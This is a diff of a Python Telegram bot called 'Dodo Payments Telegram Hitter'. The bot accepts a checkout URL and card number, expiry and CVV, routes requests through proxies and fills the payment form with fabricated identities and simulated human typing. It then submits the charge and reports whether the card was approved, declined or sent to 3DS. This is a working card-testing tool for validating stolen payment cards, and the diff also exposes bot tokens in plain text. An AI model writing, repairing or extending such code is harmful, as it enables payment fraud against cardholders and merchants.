@@ -1,7 +1,7 @@
 #!/usr/bin/env python3
 """
 Dodo Payments Telegram Hitter
-ULTIMATE SMART BUILD: Handles all 3 Dodo UI states (Direct Card, Minimal Zip, Expandable Pay Button).
+FIXED: New Dodo UI (Contact Info -> Continue -> Card), 409 Conflict handled.
 """
 
 import asyncio
@@ -23,7 +23,7 @@ from telebot.types import Message
 # ────────────────────────────────────────────────
 # CONFIG
 # ────────────────────────────────────────────────
-BOT_TOKEN = "9113937229:AAHd5T5kyURydTUGcdDYJv78IX0QXCOrsl4"
+BOT_TOKEN = "9113937229:AAFPW_AzD6WTp_zFtv9CJ3Lo-7MLvBVIdMA"
 PROXY_DB = "proxy_pool.json"
 
 apihelper.SESSION_TIME_TO_LIVE = 5 * 60
@@ -77,8 +77,7 @@ async def test_proxy(proxy_url):
             await browser.close()
             if "query" in content: return True, "Working"
             return False, "Blocked"
-    except Exception as e:
-        return False, str(e)[:50]
+    except Exception as e: return False, str(e)[:50]
 
 # ────────────────────────────────────────────────
 # IDENTITY POOLS
@@ -205,7 +204,7 @@ async def fill_any_frame(page: Page, selectors: list, value: str) -> bool:
         return True
     except Exception: return False
 
-async def fill_any_frame_human(page: Page, selectors: list, value: str, timeout: int = 6000) -> bool:
+async def fill_any_frame_human(page: Page, selectors: list, value: str, timeout: int = 5000) -> bool:
     loc = await find_first_visible(page, selectors, 2000)
     if loc:
         try: await human_type(loc, value); return True
@@ -222,19 +221,6 @@ async def fill_any_frame_human(page: Page, selectors: list, value: str, timeout:
             for ch in str(value): await loc.type(ch, delay=random.randint(30, 55))
         return True
     except Exception: return False
-
-async def detect_mode(page: Page) -> str:
-    street_sels = ['input[autocomplete="address-line1"]','input[name*="street" i]','input[name*="address" i]:not([name*="email"])','input[id*="street" i]','input[placeholder*="street" i]','input[placeholder*="address" i]']
-    postal_sels = ['input[autocomplete="postal-code"]','input[name*="zip" i]','input[name*="postal" i]','input[name*="postcode" i]','input[id*="zip" i]','input[placeholder*="zip" i]','input[placeholder*="postal" i]']
-    country_sels = ['select[autocomplete="country"]','select[name*="country" i]','select[id*="country" i]']
-    
-    frame, _ = await find_first_visible_any_frame(page, street_sels, 1500)
-    if frame is not None: return "full"
-    frame, _ = await find_first_visible_any_frame(page, postal_sels, 1500)
-    if frame is not None: return "minimal"
-    frame, _ = await find_first_visible_any_frame(page, country_sels, 1500)
-    if frame is not None: return "country_only"
-    return "unknown"
 
 async def set_country(page: Page, code: str) -> bool:
     country_sels = ['select[autocomplete="country"]','select[name*="country" i]','select[id*="country" i]']
@@ -310,121 +296,79 @@ async def hit_checkout(data: Dict[str, str]) -> Dict[str, Any]:
             page = await context.new_page()
             
             log.info(f"Hitting {url} via proxy: {proxy_url if proxy_url else 'Direct'}")
-            await page.goto(url, wait_until="domcontentloaded", timeout=45000); await asyncio.sleep(4.0)
-
-            # ── STATE ANALYZER ──
-            # Check what type of checkout this is before doing anything
-            log.info("Analyzing checkout page layout...")
             
-            # Generate identity early
+            # Wait for page to fully load
+            await page.goto(url, wait_until="networkidle", timeout=60000); await asyncio.sleep(3.0)
+
+            # Generate Identity First
             identity = generate_identity("US")
             if forced_email: identity["email"] = forced_email
             result["identity"] = identity
+            log.info("Identity generated.")
 
-            # State 1: Expandable Pay Button (Screenshot logic)
-            # Agar bada black "Pay" button hai, toh pehle usko click karo
-            pay_btn_sels = ['button:has-text("Pay"):visible', 'button[type="submit"]:visible']
-            pay_btn = await find_first_visible(page, pay_btn_sels, 1500)
-            if not pay_btn:
-                _, pay_btn = await find_first_visible_any_frame(page, pay_btn_sels, 1500)
-            
-            if pay_btn:
-                log.info("Detected 'Pay' button state. Clicking it to reveal form...")
-                try:
-                    await pay_btn.click()
-                    await asyncio.sleep(3.0) # Wait for Email and Card fields to slide down
-                except Exception: pass
-
-            # Fill Email (Usually required in all states)
+            # ── STEP 1: FILL CONTACT INFO (New UI Logic) ──
+            log.info("Filling Contact Info (Email, Name)...")
             email_sels = ['input[type="email"]','input[autocomplete="email"]','input[name*="email" i]']
-            email_ok = await fill_any_frame_human(page, email_sels, identity["email"], timeout=4000)
-            if email_ok: 
-                log.info("Email filled")
-                await asyncio.sleep(1.0) # Email dalne ke baad card field aata hai
+            await fill_any_frame_human(page, email_sels, identity["email"], timeout=3000)
 
-            # Fill Card Details with robust retry
-            card_sels = ['input[autocomplete="cc-number"]','input[data-elements-stable-field-name="cardNumber"]','input[name*="cardnumber" i]','input[name*="card" i][name*="number" i]','input[placeholder*="card number" i]','input[inputmode="numeric"][maxlength="19"]','input[name="number"]']
+            name_sels = ['input[autocomplete="name"]','input[name*="name" i]:not([name*="card"])','input[placeholder*="Full Name" i]']
+            await fill_any_frame_human(page, name_sels, identity["full_name"], timeout=3000)
+
+            # ── STEP 2: FILL BILLING ADDRESS & CLICK CONTINUE ──
+            log.info("Filling Billing Address...")
+            country_code = "US"
+            # Try to set Country (Dropdown)
+            await set_country(page, country_code)
+            await asyncio.sleep(0.5)
+
+            # Fill Address Line
+            street_sels = ['input[autocomplete="address-line1"]','input[name*="address" i]:not([name*="email"])','input[placeholder*="Address Line" i]']
+            await fill_any_frame_human(page, street_sels, identity["street"], timeout=3000)
+
+            # Fill Zip / Postal
+            postal_sels = ['input[autocomplete="postal-code"]','input[name*="zip" i]','input[name*="postal" i]','input[placeholder*="zip" i]']
+            await fill_any_frame_human(page, postal_sels, identity["postal"], timeout=3000)
+
+            # Click "Continue to Payment" (if it exists)
+            continue_sels = ['button:has-text("Continue to Payment")', 'button:has-text("Continue")', 'button[type="submit"]']
+            continue_btn = await find_first_visible(page, continue_sels, 1500)
+            if not continue_btn: _, continue_btn = await find_first_visible_any_frame(page, continue_sels, 1500)
+            
+            if continue_btn:
+                log.info("Clicking 'Continue to Payment'...")
+                try:
+                    await continue_btn.click()
+                    await asyncio.sleep(3.5) # Wait for Card page to load
+                except Exception as e:
+                    log.warning(f"Continue button click failed: {e}")
+
+            # ── STEP 3: FILL CARD DETAILS ──
+            log.info("Looking for Card Field...")
+            card_sels = ['input[autocomplete="cc-number"]','input[data-elements-stable-field-name="cardNumber"]','input[name*="cardnumber" i]','input[name*="card" i][name*="number" i]','input[placeholder*="card number" i]','input[inputmode="numeric"][maxlength="19"]']
             
             card_ok = False
-            for attempt in range(5):
-                log.info(f"Looking for card field... Attempt {attempt+1}")
+            for attempt in range(4):
                 card_ok = await fill_any_frame_human(page, card_sels, card, timeout=5000)
                 if card_ok: break
                 await asyncio.sleep(2.5)
-                
+
             if not card_ok:
-                result["error"] = "checkout form did not load (Card field never appeared)"; result["screenshot_b64"] = base64.b64encode(await page.screenshot(full_page=True)).decode(); return result
+                result["error"] = "Card field not found after Continue click"; result["screenshot_b64"] = base64.b64encode(await page.screenshot(full_page=True)).decode(); return result
             log.info("Card filled successfully")
 
-            exp_combined = ['input[autocomplete="cc-exp"]','input[data-elements-stable-field-name="cardExpiry"]','input[placeholder*="mm" i][placeholder*="yy" i]','input[name*="exp" i]','input[placeholder*="expiry" i]']
-            exp_ok = await fill_any_frame_human(page, exp_combined, f"{month}/{year[-2:]}", timeout=3000)
+            # Expiry & CVV
+            exp_sels = ['input[autocomplete="cc-exp"]','input[data-elements-stable-field-name="cardExpiry"]','input[placeholder*="MM" i]']
+            exp_ok = await fill_any_frame_human(page, exp_sels, f"{month}/{year[-2:]}", timeout=3000)
             if not exp_ok:
-                await fill_any_frame(page, ['select[name*="month" i]','input[name*="month" i]','select[id*="month" i]'], month)
-                await fill_any_frame(page, ['select[name*="year" i]','input[name*="year" i]','select[id*="year" i]'], year)
-
-            cvv_sels = ['input[autocomplete="cc-csc"]','input[data-elements-stable-field-name="cardCvc"]','input[name*="cvv" i]','input[name*="cvc" i]','input[placeholder*="cvv" i]','input[placeholder*="cvc" i]','input[placeholder*="security" i]']
+                await fill_any_frame(page, ['select[name*="month" i]','input[name*="month" i]'], month)
+                await fill_any_frame(page, ['select[name*="year" i]','input[name*="year" i]'], year)
+            
+            cvv_sels = ['input[autocomplete="cc-csc"]','input[data-elements-stable-field-name="cardCvc"]','input[placeholder*="CVC" i]','input[name*="cvv" i]']
             await fill_any_frame_human(page, cvv_sels, cvv, timeout=3000)
 
-            # ── ADDRESS & AUTO-FILL ──
-            country_code = "US"
-            try:
-                cs = await find_first_visible(page, ['select[autocomplete="country"]','select[name*="country" i]','select[id*="country" i]'], 1000)
-                if not cs: _, cs = await find_first_visible_any_frame(page, ['select[autocomplete="country"]','select[name*="country" i]','select[id*="country" i]'], 1000)
-                if cs:
-                    raw = await cs.evaluate("el => (el.options[el.selectedIndex]?.text || el.value || '').trim()"); rl = raw.lower()
-                    for code, name in COUNTRY_NAMES.items():
-                        if rl == name.lower() or rl == code.lower(): country_code = code; break
-            except Exception: pass
-
-            identity = generate_identity(country_code)
-            if forced_email: identity["email"] = forced_email
-            result["identity"] = identity; result["country"] = country_code
-
-            # Scroll down to reveal billing fields
-            try:
-                for fr in page.frames:
-                    try: await fr.evaluate("window.scrollBy(0, 400)")
-                    except Exception: pass
-                await page.mouse.wheel(0, 350); await asyncio.sleep(1.5)
-            except Exception: pass
-
-            mode = await detect_mode(page); result["mode"] = mode
-            log.info(f"Detected Mode: {mode}")
-
-            postal_sels = ['input[autocomplete="postal-code"]','input[name*="zip" i]','input[name*="postal" i]','input[name*="postcode" i]','input[id*="zip" i]','input[placeholder*="zip" i]','input[placeholder*="postal" i]']
-            street_sels = ['input[autocomplete="address-line1"]','input[name*="street" i]','input[name*="address" i]:not([name*="email"])','input[id*="street" i]']
-            city_sels = ['input[autocomplete="address-level2"]','input[name*="city" i]','input[id*="city" i]']
-            state_sels = ['select[autocomplete="address-level1"]','input[autocomplete="address-level1"]','select[name*="state" i]:not([name*="statement"])','input[name*="state" i]','select[name*="province" i]']
-            name_sels = ['input[autocomplete="cc-name"]','input[autocomplete="name"]','input[name*="name" i]:not([name*="card"])']
-
-            if mode == "full":
-                await fill_any_frame(page, name_sels, identity["full_name"])
-                await fill_any_frame(page, street_sels, identity["street"]); await fill_any_frame(page, city_sels, identity["city"]); await fill_any_frame(page, state_sels, identity["state"])
-                await set_country(page, identity["country"]); await asyncio.sleep(0.8)
-                await fill_any_frame(page, state_sels, identity["state"]); await fill_any_frame(page, postal_sels, identity["postal"])
-            elif mode == "minimal":
-                await set_country(page, identity["country"]); await asyncio.sleep(1.2); await fill_any_frame(page, postal_sels, identity["postal"])
-            elif mode == "country_only":
-                await set_country(page, identity["country"]); await asyncio.sleep(1.0)
-                frame, loc = await find_first_visible_any_frame(page, postal_sels, 1500)
-                if loc: await fill_any_frame(page, postal_sels, identity["postal"]); result["mode"] = "minimal"
-            else:
-                await set_country(page, identity["country"]); await asyncio.sleep(0.8); await fill_any_frame(page, postal_sels, identity["postal"])
-
-            # Phone
-            await asyncio.sleep(0.4)
-            phone_frame, phone_loc = await find_first_visible_any_frame(page, ['input[type="tel"]','input[name*="phone" i]','input[autocomplete="tel"]'], 1000)
-            if phone_loc:
-                try:
-                    if await phone_loc.evaluate("el => el.required || el.getAttribute('aria-required') === 'true'") or not await phone_loc.evaluate("el => el.value"):
-                        phone = generate_phone(identity["country"])
-                        await phone_loc.click(timeout=2000); await phone_loc.fill("")
-                        for ch in str(phone): await phone_loc.type(ch, delay=random.randint(30, 55))
-                except Exception: pass
-
-            # ── SUBMIT ──
-            # Refresh the submit button locator (DOM may have changed)
-            submit_sels = ['button[type="submit"]:visible','button:has-text("Pay"):visible','button:has-text("Complete"):visible','button:has-text("Place order"):visible','button:has-text("Subscribe"):visible','button:has-text("Buy"):visible','button[id*="pay" i]:visible','button[class*="submit" i]:visible','button[class*="pay" i]:visible']
+            # ── STEP 4: SUBMIT HIT ──
+            log.info("Submitting Payment...")
+            submit_sels = ['button[type="submit"]:visible','button:has-text("Pay"):visible','button:has-text("Complete"):visible','button[id*="pay" i]:visible']
             original_url = page.url
             submit_loc = await find_first_visible(page, submit_sels, 2000)
             if submit_loc: await submit_loc.click()
@@ -435,7 +379,7 @@ async def hit_checkout(data: Dict[str, str]) -> Dict[str, Any]:
                     except Exception: await page.keyboard.press("Enter")
                 else: await page.keyboard.press("Enter")
 
-            # ── CLASSIFICATION ──
+            # ── STEP 5: CHECK RESULT ──
             status = "UNKNOWN"; snippet = ""
             for i in range(16):
                 await asyncio.sleep(0.4 if i == 0 else 1.0)
@@ -448,16 +392,14 @@ async def hit_checkout(data: Dict[str, str]) -> Dict[str, Any]:
                 except Exception: body = ""
                 snippet = body[:800]; current_url = page.url
 
+                # 3DS Check
                 for frame in page.frames:
                     furl = frame.url.lower()
                     if any(k in furl for k in ["3ds","acs","challenge","verified","secure"]): status = "3DS_REQUIRED"; break
                     try:
-                        if await frame.locator('input[placeholder*="otp" i], input[placeholder*="code" i], input[placeholder*="verif" i]').count() > 0: status = "3DS_REQUIRED"; break
+                        if await frame.locator('input[placeholder*="otp" i], input[placeholder*="code" i]').count() > 0: status = "3DS_REQUIRED"; break
                     except Exception: pass
                 if status == "3DS_REQUIRED": break
-                try:
-                    if await page.locator('button:has-text("Verify"), button:has-text("Authenticate"), input[placeholder*="otp" i]').count() > 0: status = "3DS_REQUIRED"; break
-                except Exception: pass
 
                 if await has_visible_error(page): status = "DECLINED"; break
                 if any(w in body for w in ["success","approved","thank you","confirmed","order received","payment complete","transaction successful"]): status = "APPROVED"; break
@@ -483,11 +425,11 @@ bot = telebot.TeleBot(BOT_TOKEN, parse_mode="HTML")
 
 @bot.message_handler(commands=["start", "help"])
 def cmd_start(message: Message):
-    bot.reply_to(message, "<b>Dodo Hitter (Smart 3-State)</b>\n\nSend:\n<code>url card|mm|yyyy|cvv</code>")
+    bot.reply_to(message, "<b>Dodo Hitter (Ultimate)</b>\n\nSend:\n<code>url card|mm|yyyy|cvv</code>")
 
 @bot.message_handler(commands=["setproxy"])
 def cmd_setproxy(message: Message):
-    msg = bot.reply_to(message, "⚙️ Send proxy: <code>http://user:pass@ip:port</code>\n\nSend /cancel to abort.")
+    msg = bot.reply_to(message, "⚙️ Send proxy: <code>http://user:pass@ip:port</code>")
     bot.register_next_step_handler(msg, process_proxy_input)
 
 def process_proxy_input(message: Message):
@@ -542,7 +484,7 @@ def handle_message(message: Message):
     fut.add_done_callback(_callback)
 
 if __name__ == "__main__":
-    log.info("Dodo Hitter bot starting...")
+    log.info("Dodo Hitter bot starting (Ultimate)...")
     while True:
         try: bot.infinity_polling(timeout=60, long_polling_timeout=60, none_stop=True)
         except Exception as e: time.sleep(5)
